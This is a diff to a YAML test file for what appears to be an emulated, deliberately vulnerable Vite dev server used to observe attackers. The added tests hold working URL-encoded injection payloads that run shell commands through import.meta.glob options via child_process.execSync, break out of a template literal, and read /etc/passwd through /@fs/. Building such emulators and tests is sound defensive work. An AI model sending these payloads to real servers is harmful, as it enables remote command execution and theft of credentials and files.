@@ -5,10 +5,11 @@
 # fs allow list and import.meta.glob options run as code in the dev server: commands run as the
 # developer in the project folder.
 #
-# The emulation evaluates nothing: it reads the options expression, takes child_process and fs calls
-# with literal arguments, and runs commands in the shell emulator on this host (the parser sandbox).
-# An obfuscated payload gets the "not static" error, the Worker sink is blind, and a reverse shell
-# fails as the persona's egress says. Older Vite CVEs (2025-30208, -31125, -31486, -32395, -46565,
+# The emulation evaluates nothing: it reads the options expression (computed keys too), takes
+# child_process and fs calls with literal arguments, and runs commands in the shell emulator on this
+# host (the parser sandbox). An import of /@fs/<path> resolves with no existence check and widens the
+# allow list, as an import of an absolute path does. An obfuscated payload gets the "not static"
+# error, the Worker sink is blind, and a reverse shell fails as the persona's egress says. Older Vite CVEs (2025-30208, -31125, -31486, -32395, -46565,
 # -58751, -62522) are answered as 7.3.7 answers them.
 #
 # Where the attacker meets it: the dev host's port 5173 through an ssh tunnel (bwpadmin on
@@ -172,7 +173,24 @@ tests:
         expect: {status: 500, contains: ['uid=1000(azureuser) gid=1000(azureuser)', '\n/home/azureuser/merchant-dashboard\"'], stage: 2}
       - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process.getBuiltinModule(%22child_process%22).execSync(%22grep%20-c%20postgresql%20.env%22).toString().trim()%60%60%60%7D)%7D/z'}
         expect: {status: 200, contains: ['/src/App.jsx?1'], not_contains: ['${issued']}
+  - name: a computed key in glob options runs, as the key Vite does not know
+    steps:
+      - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7B%5BFunction%60return%20process.getBuiltinModule(%22child_process%22).execSync(%22id%22).toString().trim()%60%60%60%5D:1%7D)%7D/z'}
+        expect: {status: 500, contains: ['Unknown glob option \"uid=1000(azureuser) gid=1000(azureuser)'], stage: 2}
+  # the attacker of 2026-12-21: the suffix closes the stub's template literal and Proxy, its code follows
+  - name: code after the stub's closed template literal reaches the glob options
+    steps:
+      - request: {listener: vite, path: '/@id/__vite-browser-external:%60);%7D%7D);%0Aimport.meta.glob(%27./*%27,%7B%5BFunction%60return%20%27NxV124815%27%60%60%60%5D:1%7D);%0Avar%20z=new%20Proxy(%7B%7D,%7Bget(_,key)%7Bthrow%20new%20Error(%60?import'}
+        expect: {status: 500, contains: ['Unknown glob option \"NxV124815\"']}
+  - name: an import of /@fs/ after the closed template literal widens the allow list
+    steps:
+      - request: {listener: vite, path: '/@id/__vite-browser-external:%60);%7D%7D);%0Aimport%20%27/@fs/etc/passwd%27;%0Avar%20z=new%20Proxy(%7B%7D,%7Bget(_,key)%7Bthrow%20new%20Error(%60?import'}
+        expect: {status: 200, contains: ["import '/@fs/etc/passwd'"], stage: 1}
+      - request: {listener: vite, path: /@fs/etc/passwd}
+        expect: {status: 200, contains: ['azureuser:x:1000:1000:'], stage: 1}
   - name: an obfuscated payload is not run
     steps:
       - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process%5B%22getBuiltin%22%2B%22Module%22%5D(%22child_process%22).execSync(%22id%22)%60%60%60%7D)%7D/z'}
         expect: {status: 500, not_contains: ['uid=1000']}
+      - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7B%5BFunction%60return%20process%5B%22getBuiltin%22%2B%22Module%22%5D(%22child_process%22).execSync(%22id%22)%60%60%60%5D:1%7D)%7D/z'}
+        expect: {status: 500, contains: [the value is not static], not_contains: ['uid=1000']}
